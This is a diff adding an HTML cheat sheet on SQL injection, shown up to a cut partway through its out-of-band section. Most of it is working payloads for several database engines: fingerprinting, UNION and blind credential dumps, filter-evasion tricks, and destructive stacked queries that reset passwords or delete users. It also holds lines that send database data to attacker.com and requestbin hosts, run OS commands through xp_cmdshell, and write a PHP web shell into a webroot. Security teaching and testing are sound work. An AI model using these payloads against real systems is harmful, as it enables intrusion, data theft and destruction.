@@ -1,0 +1,947 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>SQL Injection Breakdown - Types, Payloads, Tools</title>
+<style>
+:root{--bg:#f6f8fa;--panel:#fff;--fg:#16202b;--muted:#5c6b7a;--line:#dbe1e8;
+--ac:#0e7ab8;--ac2:#e8f3fa;--alt:#f1f5f9;--code:#0d1b2a;--codefg:#d7e3ef;--warn:#b42318}
+[data-theme=dark]{--bg:#0e1621;--panel:#141d28;--fg:#e6edf5;--muted:#98a6b4;--line:#243140;
+--ac:#4cb0e8;--ac2:#182430;--alt:#1a2531;--code:#0a121d;--codefg:#d7e3ef;--warn:#f27b8b}
+*{box-sizing:border-box}
+body{margin:0;background:var(--bg);color:var(--fg);
+font:15px/1.55 system-ui,-apple-system,Segoe UI,Roboto,Arial,sans-serif}
+h1{font-size:1.3rem;margin:0}
+h2{font-size:1.12rem;margin:0 0 10px;padding-bottom:6px;border-bottom:1px solid var(--line)}
+h3{font-size:.92rem;margin:14px 0 5px;color:var(--ac);text-transform:uppercase;letter-spacing:.03em}
+h4{font-size:.86rem;margin:10px 0 4px;color:var(--muted);text-transform:uppercase;letter-spacing:.03em}
+a{color:var(--ac)}
+pre{background:var(--code);color:var(--codefg);padding:10px 12px;border-radius:7px;
+overflow-x:auto;font-size:.82rem;line-height:1.5;white-space:pre-wrap;word-wrap:break-word}
+code{font-family:ui-monospace,Menlo,Consolas,monospace;font-size:.88em}
+ul,ol{margin:6px 0 6px 20px}li{margin:2px 0}
+table{width:100%;border-collapse:collapse;margin:10px 0;font-size:.85rem}
+th,td{border:1px solid var(--line);padding:5px 7px;text-align:left;vertical-align:top}
+th{background:var(--ac2);font-weight:600}
+tbody tr:nth-child(even){background:var(--alt)}
+.tw{overflow-x:auto}
+code.t{background:var(--alt);border:1px solid var(--line);border-radius:4px;padding:1px 5px}
+#bar{position:sticky;top:0;z-index:60;display:flex;gap:8px;align-items:center;flex-wrap:wrap;
+padding:10px 14px;background:var(--panel);border-bottom:1px solid var(--line)}
+#bar b{margin-right:auto}
+button,input{border:1px solid var(--line);background:var(--panel);color:var(--fg);
+padding:6px 9px;border-radius:6px;font:inherit;font-size:.84rem;cursor:pointer}
+input{cursor:text}button:hover{border-color:var(--ac);color:var(--ac)}
+#wrap{display:grid;grid-template-columns:230px 1fr;gap:20px;max-width:1180px;margin:0 auto;padding:14px}
+@media(max-width:880px){#wrap{grid-template-columns:1fr}}
+#toc{position:sticky;top:58px;align-self:start;max-height:calc(100vh - 80px);overflow:auto;
+background:var(--panel);border:1px solid var(--line);border-radius:9px;padding:10px;font-size:.85rem}
+#toc b{font-size:.8rem;color:var(--muted)}
+#toc ol{padding-left:18px;margin:6px 0 0}
+#toc a{text-decoration:none}#toc a:hover{text-decoration:underline}
+section{background:var(--panel);border:1px solid var(--line);border-radius:9px;
+padding:12px 14px;margin:0 0 12px}
+section.hidden{display:none}
+.note{background:var(--ac2);border-left:3px solid var(--ac);padding:8px 11px;border-radius:6px;margin:9px 0}
+.warn{background:#fdf0ef;border-left:3px solid var(--warn);padding:8px 11px;border-radius:6px;margin:9px 0}
+.cards{display:grid;grid-template-columns:repeat(auto-fit,minmax(180px,1fr));gap:9px}
+.cards div{background:var(--panel);border:1px solid var(--line);border-radius:7px;padding:8px 10px}
+.cards b{display:block;color:var(--ac)}
+.tag{display:inline-block;background:var(--alt);border:1px solid var(--line);
+border-radius:20px;padding:2px 9px;font-size:.78rem;margin:2px 4px 2px 0}
+footer{max-width:1180px;margin:0 auto;padding:16px;color:var(--muted);font-size:.8rem}
+@media print{#bar,#toc{display:none}#wrap{grid-template-columns:1fr;padding:0}
+body{background:#fff;color:#000}section{break-inside:avoid;border:none}a{color:#000}}
+</style>
+</head>
+<body data-theme="light">
+
+<div id="bar">
+  <b>SQL Injection Breakdown</b>
+  <input id="q" placeholder="Filter topics..." oninput="filter(this.value)">
+  <button onclick="tog()">Dark / Light</button>
+  <button onclick="window.print()">Print / PDF</button>
+  <button onclick="dl()">Download .html</button>
+</div>
+
+<div id="wrap">
+<nav id="toc"><b>Contents (auto)</b></nav>
+
+<div id="main">
+
+<!-- ================= 1 ================= -->
+<section id="s1" data-n="1"><h2>What SQL Injection Actually Is</h2>
+<p><b>Root cause:</b> the application puts attacker-controlled data inside a SQL string <i>as literal SQL</i>,
+instead of passing it as <i>data</i>. The database cannot tell "user input" from "my query", so any syntax you
+type becomes executable.</p>
+<pre>SELECT * FROM users WHERE email = '$input' AND pw = '$pw'</pre>
+<p>Input <code>x' OR '1'='1' --</code> produces:</p>
+<pre>SELECT * FROM users WHERE email = 'x' OR '1'='1' --' AND pw = '...'</pre>
+<p>The predicate is always true and the password check is commented out. <b>Injection = logic control + data exfiltration.</b></p>
+<h3>Why it exists</h3>
+<ul>
+<li>String concatenation into queries (the classic bug)</li>
+<li>Dynamic SQL inside stored procedures (<code>EXEC()</code>, <code>sp_executesql</code>, plpgsql, PL/SQL)</li>
+<li>ORM raw escapes (<code>raw()</code>, <code>extra()</code>, <code>query()</code>, <code>orderBy()</code> string interpolation)</li>
+<li>Sorting/filtering by user input (<code>ORDER BY $col</code>, <code>LIMIT $n</code>) - parameters can't bind identifiers</li>
+<li>Second-order: value is stored safely, then concatenated later</li>
+</ul>
+<h3>Impact ladder</h3>
+<p>Auth bypass &rarr; read any row &rarr; read schema &rarr; read server files &rarr; write files &rarr;
+execute OS commands &rarr; escalate to sysadmin/root &rarr; pivot to the network. Every stage depends on
+<i>which DB engine and which account</i>.</p>
+</section>
+
+<!-- ================= 2 ================= -->
+<section id="s2" data-n="2"><h2>The Injection Surface (Where Input Enters)</h2>
+<div class="tw"><table>
+<tr><th>Surface</th><th>Example</th><th>Notes</th></tr>
+<tr><td>GET param</td><td><code>?id=1</code></td><td>Most common; URL-encoded, easy to test</td></tr>
+<tr><td>POST body</td><td><code>user=x&amp;pw=y</code></td><td>Login forms, JSON APIs</td></tr>
+<tr><td>REST path</td><td><code>/api/items/{id}</code></td><td>Often concatenated server-side</td></tr>
+<tr><td>JSON body</td><td><code>{"filter":"1' OR 1=1"}</code></td><td>Nested keys hide injection points</td></tr>
+<tr><td>XML</td><td><code>&lt;query&gt;1'&lt;/query&gt;</code></td><td>XXE + SQLi together</td></tr>
+<tr><td>Cookie</td><td><code>session=; id=1</code></td><td>Frequently forgotten in scans</td></tr>
+<tr><td>HTTP header</td><td><code>User-Agent</code>, <code>Referer</code>, <code>X-Forwarded-For</code>, <code>Accept-Language</code></td><td>Header-based SQLi; used for logging/user tracking</td></tr>
+<tr><td>Search / filter</td><td><code>?q=%25%</code></td><td>LIKE queries - <code>%</code> and <code>_</code> need care</td></tr>
+<tr><td>Sort / paginate</td><td><code>?sort=price&amp;dir=asc&amp;page=2</code></td><td><code>ORDER BY</code> / <code>LIMIT</code> - cannot be bound as literals</td></tr>
+<tr><td>Second-order</td><td>value stored now, reused later</td><td>Register a payload, log in later</td></tr>
+<tr><td>Stored procedure arg</td><td><code>CALL p(:q)</code></td><td>Dynamic SQL inside the proc</td></tr>
+<tr><td>File import / report template</td><td>CSV, PDF, SSRS</td><td>SQL fragment inside templates</td></tr>
+</table></div>
+<div class="note"><b>Scan everything.</b> Most missed SQLi is in headers, cookies, JSON paths and sort parameters - not the obvious GET params.</div>
+</section>
+
+<!-- ================= 3 ================= -->
+<section id="s3" data-n="3"><h2>Detection &amp; DB Fingerprinting</h2>
+<h3>Tell-tale inputs (probe, don't assume)</h3>
+<pre>'              "          \          " or "1"="1
+'--            \'          -- -        -- #          /*
+1 AND 1=1     1 AND 1=2    1 AND 1=0
+1'            1''          1')         1"))
+%27  %20  %25  %23  %2D%2D  %2F%2A</pre>
+<h4>Signals</h4>
+<ul>
+<li><b>Verbatim DB error</b> &rarr; error-based (fastest path)</li>
+<li><b>Boolean delta</b> (page normal vs broken, row count changes) &rarr; blind</li>
+<li><b>Response delay</b> &rarr; time-based</li>
+<li><b>HTTP 500 vs 200</b>, error text containing <code>SQLSTATE</code>, <code>ORA-</code>, <code>ERROR 1064</code>, <code>Msg 102</code></li>
+</ul>
+<h3>Fingerprint payloads</h3>
+<div class="tw"><table>
+<tr><th>Engine</th><th>Identity payloads</th><th>Distinctive error / feature</th></tr>
+<tr><td>MySQL / MariaDB</td><td><code>@@version</code>, <code>version()</code>, <code>@@basedir</code>, <code>@@datadir</code>, <code>user()</code>, <code>@@hostname</code>, <code>@@version_compile_os</code></td><td><code>ERROR 1064</code> syntax, <code>#</code> comments, <code>@@</code> vars</td></tr>
+<tr><td>MS SQL Server</td><td><code>@@version</code>, <code>@@SERVERNAME</code>, <code>@@DBNAME</code>, <code>SERVERPROPERTY('ProductVersion')</code>, <code>HOST_NAME()</code></td><td><code>Msg 102/105</code>, <code>;</code> stacked, <code>--</code> comments, <code>xp_cmdshell</code></td></tr>
+<tr><td>PostgreSQL</td><td><code>version()</code>, <code>current_database()</code>, <code>current_user</code>, <code>pg_backend_pid()</code>, <code>inet_server_addr()</code></td><td><code>SQLSTATE[42601]</code>, <code>::</code> casts, <code>||</code> concat</td></tr>
+<tr><td>Oracle</td><td><code>SELECT banner FROM v$version</code>, <code>sys_context('USERENV','SERVER_HOST')</code>, <code>instance_name</code> from <code>v$instance</code></td><td><code>ORA-00933</code>, <code>DUAL</code>, <code>FROM DUAL</code>, <code>CHR()</code></td></tr>
+<tr><td>SQLite</td><td><code>SELECT sqlite_version()</code>, <code>SELECT * FROM sqlite_master</code></td><td>No <code>information_schema</code>, weak typing (casts rarely error), stacked queries ok</td></tr>
+<tr><td>DB2</td><td><code>CURRENT SERVER</code>, <code>CURRENT USER FROM SYSIBM.SYSDUMMY1</code></td><td><code>SQLCODE</code>/-1000 style</td></tr>
+<tr><td>Sybase / ASE</td><td><code>@@version</code>, <code>@@servername</code></td><td>T-SQL dialect, older functions</td></tr>
+</table></div>
+<p><b>Column-count probes:</b> <code>' ORDER BY 3--</code> works, <code>ORDER BY 4--</code> errors &rarr; N columns.
+Then <code>' UNION SELECT NULL,NULL,NULL--</code> to type-check.</p>
+</section>
+
+<!-- ================= 4 ================= -->
+<section id="s4" data-n="4"><h2>The Master Taxonomy</h2>
+<p>Every injection is a combination of three orthogonal axes. Learn this grid and you can classify any technique.</p>
+<h3>Axis 1 - Response channel (what comes back to you)</h3>
+<div class="cards">
+<div><b>In-band / Classic</b>Error-based, Union-based, Boolean blind, Time-based</div>
+<div><b>Out-of-band (OOB)</b>DNS exfil, HTTP exfil, UDF/pipe tricks</div>
+<div><b>Blind (all of these)</b>No data in response - infer bit by bit</div>
+<div><b>Stacked / Multi-statement</b><code>;</code> then a second statement (UPDATE/DELETE/DROP)</div>
+</div>
+<h3>Axis 2 - Context / where it lands</h3>
+<table>
+<tr><th>Context</th><th>Shape</th><th>Trick</th></tr>
+<tr><td>Numeric literal</td><td><code>id=1</code></td><td>No quotes needed: <code>AND 1=1</code></td></tr>
+<tr><td>String, single quote</td><td><code>name='x'</code></td><td>Break with <code>'</code> then <code>--</code> or <code>#</code></td></tr>
+<tr><td>String, double quote</td><td><code>name="x"</code></td><td><code>"</code> then comment</td></tr>
+<tr><td>Closing parenthesis</td><td><code>IN (...)</code>, function args</td><td>Close with <code>')</code> then <code>--</code></td></tr>
+<tr><td>LIKE query</td><td><code>LIKE '%x%'</code></td><td>Escape % and _; inject inside the pattern</td></tr>
+<tr><td>ORDER BY / LIMIT</td><td><code>ORDER BY $col LIMIT $n</code></td><td>Not bindable &rarr; use CASE, IF, or stacked queries</td></tr>
+<tr><td>INSERT / UPDATE</td><td><code>INSERT ... VALUES ('$v')</code></td><td>Inject extra rows or subselects; second-order later</td></tr>
+<tr><td>Header / User-Agent</td><td><code>' AND ...</code></td><td>Often logged raw into a query</td></tr>
+<tr><td>JSON / XPath</td><td><code>{"f":"x' OR ..."}</code></td><td>Same rules, harder to spot</td></tr>
+</table>
+<h3>Axis 3 - Depth (how much you can prove/extract)</h3>
+<ol>
+<li>Confirm (error or boolean or sleep)</li>
+<li>Identify engine + version</li>
+<li>Enumerate DBs &rarr; tables &rarr; columns</li>
+<li>Extract one value, then all rows</li>
+<li>Files (read/write), then OS shell, then privilege escalation</li>
+</ol>
+<div class="note"><b>Rule of thumb:</b> error-based &gt; union &gt; boolean blind &gt; time-based &gt; OOB. Use the fastest one your target allows.</div>
+</section>
+
+<!-- ================= 5 ================= -->
+<section id="s5" data-n="5"><h2>Type 1 - Error-Based SQLi</h2>
+<p><b>Concept:</b> force the engine to error <i>with your subquery embedded in the error text</i>, so the DB tells you the answer.</p>
+<h3>Native errors (free, engine-dependent)</h3>
+<div class="tw"><table>
+<tr><th>Engine</th><th>Trigger</th><th>Payload</th><th>Error text leaks</th></tr>
+<tr><td>MySQL</td><td>ExtractValue / UpdateXML (XPath)</td><td><code>' AND extractvalue(1,concat(0x7e,(SELECT user())))#</code></td><td><code>XPATH syntax error: '~root@localhost'</code></td></tr>
+<tr><td>MySQL</td><td><code>exp(~select)</code> overflow</td><td><code>' AND exp(~(SELECT * FROM (SELECT user())a))#</code></td><td><code>DOUBLE value is out of range</code></td></tr>
+<tr><td>MySQL</td><td><code>floor(rand()*2)</code> + GROUP BY dup key</td><td><code>' AND (SELECT floor(rand(0)*2)) FROM information_schema.tables GROUP BY 1#</code></td><td><code>Duplicate entry</code></td></tr>
+<tr><td>MySQL 8</td><td><code>json_extract</code> / <code>JSON_VALID</code> errors</td><td><code>' AND JSON_EXTRACT(1,(SELECT user()))#</code></td><td><code>Invalid JSON path</code></td></tr>
+<tr><td>MSSQL</td><td><code>CONVERT(int, ...)</code> / <code>CAST</code></td><td><code>' AND 1=CONVERT(int,(SELECT @@version))--</code></td><td><code>Conversion failed when converting ... '11.0.2016'</code></td></tr>
+<tr><td>MSSQL</td><td><code>CAST</code> on a subselect</td><td><code>' AND 1=CAST((SELECT TOP 1 name FROM sysobjects) AS int)--</code></td><td>Leaks the object name</td></tr>
+<tr><td>PostgreSQL</td><td><code>::int</code> cast of concatenated text</td><td><code>' AND CAST('a'||(SELECT version()) AS INT)=1--</code></td><td><code>invalid input syntax for type integer: "a15.3"</code></td></tr>
+<tr><td>PostgreSQL</td><td><code>::json</code>, <code>RAISE EXCEPTION</code></td><td><code>' AND CAST((SELECT current_user) AS json)--</code></td><td>JSON error with your value</td></tr>
+<tr><td>Oracle</td><td><code>CTXSYS.DRITHSX.SN</code> (Oracle Text)</td><td><code>' AND ctxsys.drithsx.sn(1,(SELECT banner FROM v$version WHERE ROWNUM&lt;1))&gt;1--</code></td><td><code>ORA-20000: user defined error</code> w/ banner</td></tr>
+<tr><td>Oracle</td><td><code>UTL_INADDR.GET_HOST_NAME</code> (DNS + error)</td><td><code>' AND utl_inaddr.get_host_name((SELECT banner FROM v$version WHERE ROWNUM&lt;1))=1--</code></td><td><code>ORA-12154</code> / DNS resolve of your string</td></tr>
+<tr><td>Oracle</td><td><code>EXTRACTXML</code>, <code>sys.dbms_utility.format_error_stack</code></td><td><code>' AND sys.dbms_utility.format_error_stack='x'--</code></td><td>Full stack incl. your value</td></tr>
+<tr><td>SQLite</td><td>Column/table name errors, JSON1, triggers</td><td><code>' AND json_extract(1,(SELECT sqlite_version()))--</code> ; or rely on <code>no such column</code></td><td><code>no such column: x</code> is a blind oracle</td></tr>
+</table></div>
+<h3>How to exploit it</h3>
+<ol>
+<li>Trigger an error and read the echoed string.</li>
+<li>Wrap the subquery so the whole answer fits inside the error text (truncate with <code>substr(...,1,60)</code>, <code>top 1</code>, <code>rownum&lt;1</code>).</li>
+<li>Repeat per value: <code>substring(...,1,20)</code>, <code>substring(...,21,20)</code>, ...</li>
+</ol>
+<div class="warn">Error-based is <b>fast but brittle</b>: some engines strip errors, some functions are disabled, and WAFs block <code>extractvalue</code>/<code>updatexml</code>/<code>CAST</code>. Keep a blind fallback.</div>
+</section>
+
+<!-- ================= 6 ================= -->
+<section id="s6" data-n="6"><h2>Type 2 - UNION-Based SQLi</h2>
+<p><b>Concept:</b> inject a second <code>SELECT</code> whose columns line up with the original, so your data renders on the page.</p>
+<h3>The procedure (do it in this order)</h3>
+<pre>1. Find column count     : ' ORDER BY 3--      /  ORDER BY 4--  (errors)
+2. Type-safe UNION       : ' UNION SELECT NULL,NULL,NULL--   (fill NULLs, not values)
+3. Find renderable slots : ' UNION SELECT NULL,'a',NULL--    then vary which slot
+   (or: ' UNION SELECT NULL,@@version,NULL--  and look for 11.x on the page)
+4. Read the schema       : ' UNION SELECT NULL,table_name,NULL FROM information_schema.tables--
+5. Read column names     : ' UNION SELECT NULL,column_name,NULL FROM information_schema.columns
+                          WHERE table_name='users'--
+6. Dump data             : ' UNION SELECT NULL,concat(user,':',password),NULL FROM users--
+7. Group / aggregate     : ' UNION SELECT NULL,group_concat(email),NULL FROM users--
+8. Control row count     : ' UNION SELECT NULL,group_concat(x),NULL FROM t GROUP BY y--
+9. Stack (if allowed)    : '; UPDATE users SET pw='x' WHERE id=1--</pre>
+<div class="tw"><table>
+<tr><th>Engine</th><th>Schema source</th><th>Concat</th><th>Limit rows</th><th>NULL rules</th></tr>
+<tr><td>MySQL</td><td><code>information_schema</code></td><td><code>concat()</code>, <code>concat_ws()</code></td><td><code>LIMIT 0,10</code></td><td>UNION columns must match type; NULLs coerce</td></tr>
+<tr><td>MSSQL</td><td><code>information_schema</code>, <code>sys.*</code>, <code>sysobjects</code></td><td><code>+</code>, <code>CONCAT()</code>, <code>CONCAT_WS</code></td><td><code>TOP 10</code>, <code>OFFSET FETCH</code></td><td>Types must be convertible; <code>varchar</code> preferred</td></tr>
+<tr><td>PostgreSQL</td><td><code>information_schema</code>, <code>pg_catalog</code></td><td><code>||</code>, <code>concat()</code></td><td><code>LIMIT 10 OFFSET 0</code></td><td><code>UNION ALL SELECT NULL::text</code> casts help</td></tr>
+<tr><td>Oracle</td><td><code>user_tables</code>, <code>all_tables</code>, <code>user_col_columns</code>, <code>v$</code></td><td><code>||</code>, <code>concat()</code></td><td><code>WHERE ROWNUM&lt;=10</code>, <code>FETCH FIRST</code></td><td>Every column needs <code>FROM DUAL</code></td></tr>
+<tr><td>SQLite</td><td><code>sqlite_master</code></td><td><code>||</code>, <code>concat()</code></td><td><code>LIMIT</code></td><td>Weak typing; NULLs fine</td></tr>
+</table></div>
+<div class="warn"><b>Order matters:</b> UNION is ordered by the <i>original</i> query. If you can't control ordering, use <code>ORDER BY</code> inside a subselect or accept whatever order comes back and dump with <code>group_concat</code> instead of row-by-row.</div>
+</section>
+
+<!-- ================= 7 ================= -->
+<section id="s7" data-n="7"><h2>Type 3 - Boolean-Based Blind SQLi</h2>
+<p><b>Concept:</b> the app gives you a true/false oracle (page renders / doesn't render, "Welcome" vs "Login failed",
+row count changes, HTTP 200 vs 500, image returns). You ask yes/no questions and binary-search the answer.</p>
+<h3>Core oracle payloads</h3>
+<pre>AND 1=1        -> normal   AND 1=2      -> broken (control pair)
+AND (SELECT COUNT(*) FROM users)&gt;0
+AND (SELECT COUNT(*) FROM information_schema.tables WHERE table_name='users')&gt;0
+AND (SELECT COUNT(*) FROM information_schema.columns WHERE table_name='users' AND column_name='password')&gt;0
+AND SUBSTRING((SELECT user()),1,1) = 'r'
+AND (SELECT LEN(user()))&gt;10
+AND ASCII(SUBSTRING(user(),1,1))&gt;100          -- binary search on the value
+AND MID(user(),1,1) LIKE 'r%'
+AND (SELECT @@version) LIKE '5%'              -- MySQL
+AND (SELECT banner FROM v$version WHERE ROWNUM&lt;1) LIKE 'Oracle%'
+AND current_database() LIKE 'app%'            -- PostgreSQL</pre>
+<h3>The extraction loop (per character)</h3>
+<pre>For pos = 1,2,3,... :
+  1. Length: AND LENGTH(str)&gt;N  (or LEN, or CHAR_LENGTH)  -- binary search N
+  2. Char:   binary search ASCII(MID(str,pos,1)) &gt; M
+             8 queries worst case per char (~3 with a good loop)
+  3. Build the string locally.</pre>
+<div class="tw"><table>
+<tr><th>Function</th><th>Engine</th></tr>
+<tr><td><code>len()</code></td><td>MSSQL, Oracle (<code>length()</code>)</td></tr>
+<tr><td><code>length()</code>, <code>char_length()</code></td><td>MySQL, PostgreSQL, SQLite</td></tr>
+<tr><td><code>substr()</code> / <code>substring()</code></td><td>All</td></tr>
+<tr><td><code>mid()</code></td><td>MySQL</td></tr>
+<tr><td><code>ascii()</code> / <code>ord()</code> / <code>to_bin()</code></td><td>MySQL (<code>ascii</code>), PG (<code>ascii</code>), MSSQL (<code>ascii</code>), Oracle (<code>ascii</code>)</td></tr>
+<tr><td><code>chr()</code></td><td>Oracle (<code>chr</code>), MySQL (<code>char</code>), PG (<code>chr</code>), MSSQL (<code>char</code>)</td></tr>
+<tr><td><code>rawtohex()</code></td><td>Oracle</td></tr>
+</table></div>
+<h3>Conditional forms (the engine-agnostic version)</h3>
+<pre>IF(cond, 'true-marker', 'false-marker')      -- MySQL, MSSQL, Oracle
+CASE WHEN cond THEN 'a' ELSE 'b' END         -- universal, WAF-proof
+IFNULL(cond,'x') / COALESCE / NVL
+SELECT IF(ascii(mid(user(),1,1))&gt;110, 'T','F')
+AND (SELECT CASE WHEN (SELECT COUNT(*) FROM users)&gt;0 THEN 1 ELSE 0 END)</pre>
+<div class="note"><b>WAF-proof trick:</b> <code>CASE WHEN ... THEN ... ELSE ... END</code> avoids <code>IF</code>,
+<code>AND/OR</code>, <code>=</code>, and quotes - the most common filters.</div>
+<h3>What you can answer with booleans</h3>
+<ul>
+<li>Exists? (<code>COUNT(*)&gt;0</code>)</li>
+<li>Version / OS / user (<code>@@version LIKE '11%'</code>)</li>
+<li>Table names letter by letter (<code>MID(name,1,1)='a'</code>)</li>
+<li>Row-by-row dumps (<code>MID(col,pos,1)</code>)</li>
+<li>Password guesses, hashes (<code>MID(hash,1,4)='2123'</code>)</li>
+<li>Anything - it's a 1-bit-per-query oracle, so speed is the constraint</li>
+</ul>
+</section>
+
+<!-- ================= 8 ================= -->
+<section id="s8" data-n="8"><h2>Type 4 - Time-Based Blind SQLi</h2>
+<p><b>Concept:</b> when there is <i>no</i> visual difference, make the DB <i>take a measurable amount of time</i>
+only if your condition is true. Response time becomes the oracle.</p>
+<div class="tw"><table>
+<tr><th>Engine</th><th>Delay primitive</th><th>Payload</th></tr>
+<tr><td>MySQL</td><td><code>SLEEP()</code></td><td><code>' AND SLEEP(5)#</code> ; <code>AND IF(ascii(mid(user(),1,1))&gt;110,SLEEP(5),0)#</code></td></tr>
+<tr><td>MySQL</td><td><code>BENCHMARK()</code></td><td><code>AND benchmark(5000000,md5('a'))#</code></td></tr>
+<tr><td>MySQL</td><td>Heavy join (no sleep needed)</td><td><code>AND (SELECT COUNT(*) FROM information_schema.tables A, information_schema.tables B)&gt;0#</code></td></tr>
+<tr><td>MS SQL Server</td><td><code>WAITFOR DELAY</code></td><td><code>'; WAITFOR DELAY '0:0:5'--</code> ; <code>IF(ascii(mid(user(),1,1))&gt;110) WAITFOR DELAY '0:0:5'--</code></td></tr>
+<tr><td>MS SQL Server</td><td>Heavy cartesian / loop</td><td><code>AND (SELECT COUNT(*) FROM sysobjects A, sysobjects B)&gt;0--</code></td></tr>
+<tr><td>PostgreSQL</td><td><code>pg_sleep()</code></td><td><code>AND pg_sleep(5)--</code> ; <code>AND (SELECT pg_sleep(5)) IS NOT NULL--</code></td></tr>
+<tr><td>PostgreSQL</td><td>Heavy <code>generate_series</code></td><td><code>AND 1=(SELECT COUNT(*) FROM generate_series(1,1000000))--</code></td></tr>
+<tr><td>Oracle</td><td><code>DBMS_PIPE.RECEIVE_MESSAGE</code></td><td><code>AND DBMS_PIPE.RECEIVE_MESSAGE('a',5)&gt;0--</code> (needs privilege)</td></tr>
+<tr><td>Oracle</td><td><code>dbms_lock.sleep</code></td><td><code>AND dbms_lock.sleep(5)--</code></td></tr>
+<tr><td>Oracle</td><td>Heavy cartesian (no package needed)</td><td><code>AND (SELECT COUNT(*) FROM ALL_TABLES A, ALL_TABLES B WHERE ROWNUM&lt;5000)&gt;0--</code></td></tr>
+<tr><td>SQLite</td><td><code>randomblob()</code> / heavy LIKE</td><td><code>' AND randomblob(100000000) IS NOT NULL--</code> ; <code>AND 1 LIKE '%'||randomblob(100000000)||'%'--</code></td></tr>
+<tr><td>DB2 / Sybase</td><td><code>WAITFOR</code> / heavy cartesian</td><td><code>AND 1=1 AND (SELECT COUNT(*) FROM sysibm.sysdummy1 A, sysibm.sysdummy1 B)&gt;0</code></td></tr>
+</table></div>
+<h3>Practical rules</h3>
+<ul>
+<li><b>Baseline first:</b> 10 normal requests, note p95 latency; then use a delay well above that (5-15s).</li>
+<li><b>Use binary search, not linear:</b> <code>&gt;64</code>, <code>&gt;96</code>, <code>&gt;110</code>, ... ~7 queries per char.</li>
+<li><b>Conditional sleep:</b> <code>IF(cond,SLEEP(5),0)</code> / <code>CASE WHEN cond THEN ...</code> /
+<code>SELECT pg_sleep(5) WHERE cond</code> / <code>WAITFOR DELAY</code> only when true.</li>
+<li><b>Parallelize:</b> sqlmap <code>--threads</code>, or split the string into chunks and run N threads.</li>
+<li><b>Watch for false positives:</b> cache, connection pool, load spikes - always re-confirm the control pair.</li>
+</ul>
+<div class="warn">Time-based is the <b>slowest but most reliable</b> channel: it works even when errors are stripped,
+headers are logged, and the page never changes. It is the last resort and the first fallback.</div>
+</section>
+
+<!-- ================= 9 ================= -->
+<section id="s9" data-n="9"><h2>Type 5 - Stacked / Multiple Statement SQLi</h2>
+<p><b>Concept:</b> end the current statement and append a second one with <code>;</code>. This is how you get
+<b>writes</b> (INSERT/UPDATE/DELETE/DROP) instead of just reads.</p>
+<pre>id=1; UPDATE users SET pw='hacked' WHERE id=1--
+id=1; INSERT INTO logs(x) VALUES ('pwn')--
+id=1; DELETE FROM users WHERE '1'='1'--
+id=1; CREATE TABLE t(a int)--
+id=1; DROP TABLE t--
+id=1'; WAITFOR DELAY '0:0:5'--          (MSSQL time + stacked)
+id=1 AND (SELECT COUNT(*) FROM users)&gt;0; SELECT 1--</pre>
+<div class="tw"><table>
+<tr><th>Engine / driver</th><th>Stacked queries?</th><th>Note</th></tr>
+<tr><td>MSSQL (SSMS, sqlcmd)</td><td>Yes</td><td>Most permissive; <code>sp_executesql</code> also allows batching</td></tr>
+<tr><td>PostgreSQL</td><td>Yes</td><td>Multi-statement allowed via libpq / psql</td></tr>
+<tr><td>SQLite</td><td>Yes</td><td>Very permissive; <code>ATTACH DATABASE</code> = write</td></tr>
+<tr><td>MySQL</td><td>Depends</td><td><code>mysqli::multi_query</code>, <code>PDO::exec</code>, <code>mysql_query</code> multi &rarr; yes. Default single-query APIs &rarr; no</td></tr>
+<tr><td>Oracle</td><td>No</td><td>One statement per call; use <code>BEGIN...END</code>, <code>DBMS_PIPE</code>, <code>UTL_HTTP</code>, external jobs</td></tr>
+<tr><td>PHP PDO emulated</td><td>Sometimes</td><td><code>PDO::ATTR_EMULATE_PREPARES</code> changes behaviour</td></tr>
+</table></div>
+<h3>What stacked unlocks</h3>
+<ul>
+<li><b>Write access</b> - deface, inject admin users, flip flags</li>
+<li><b>Time-based</b> - <code>; WAITFOR DELAY</code> gives a clean boolean channel</li>
+<li><b>OOB</b> - <code>; SELECT ... INTO OUTFILE</code>, <code>; EXEC xp_cmdshell</code></li>
+<li><b>Schema mutation</b> - create a table then UNION into it</li>
+<li><b>Destructive</b> - the classic "DROP DATABASE" proof (be careful on prod)</li>
+</ul>
+<div class="note"><b>Detection:</b> <code>';</code> then <code>--</code> vs <code>'</code> alone; or append a harmless second
+statement and watch for an error vs success. Many WAFs and drivers strip <code>;</code>.</div>
+</section>
+
+<!-- ================= 10 ================= -->
+<section id="s10" data-n="10"><h2>Type 6 - Out-of-Band (OOB) SQLi</h2>
+<p><b>Concept:</b> no response data at all (or all data blocked) &rarr; make the DB call <b>out</b> to a server
+you control (DNS, HTTP, SMTP, pipe) and read your payload back there.</p>
+<h3>DNS exfiltration</h3>
+<pre>-- MySQL: UDF / DNS via load_file trick, or:
+AND (SELECT load_file(concat('\\\\',(SELECT user()),'.abc123.requestbin.io\\a')))=1
+
+-- MSSQL: xp_cmdshell + resolve
+'; EXEC master..xp_cmdshell 'nslookup ' + CAST((SELECT @@version) AS varchar(200)) + '.abc.requestbin.io'
+
+-- Oracle: UTL_INADDR
+AND utl_inaddr.get_host_name((SELECT banner FROM v$version WHERE ROWNUM&lt;1))=1
+
+-- PostgreSQL: no native DNS - use http/dblink
+AND (SELECT dblink_connect('host=attacker.com dbname=x'))
+AND http_get('http://attacker.com/'||encode((SELECT version)::bytea,'hex'))</pre>
+<h3>HTTP exfiltration</h3>
+<div class="tw"><table>
+<tr><th>Engine</th><th>Primitive</th><th>Example</th></tr>
+<tr><td>Oracle</td><td><code>UTL_HTTP.REQUEST</code>, <code>UTL_HTTP.BEGIN_REQUEST</code>, <code>UTL_MAIL</code>, <code>UTL_TCP</code>, <code>UTL_SMTP</code>, <code>DBMS_PIPE</code>, <code>DBMS_LDAP</code>, <code>UTL_FILE</code></td><td><code>SELECT utl_http.request('http://attacker/'||(SELECT user()) FROM DUAL) FROM DUAL</code></td></tr>
+<tr><td>MySQL</td><td><code>load_file()</code> + UNC/HTTP, <code>INTO OUTFILE</code> to webroot, UDF <code>sys_exec</code>, <code>INTO OUTFILE '/var/www/html/shell.php'</code></td><td><code>SELECT '&lt;?php system($_GET[0]);?&gt;' INTO OUTFILE '/var/www/html/x.php'</code></td></tr>
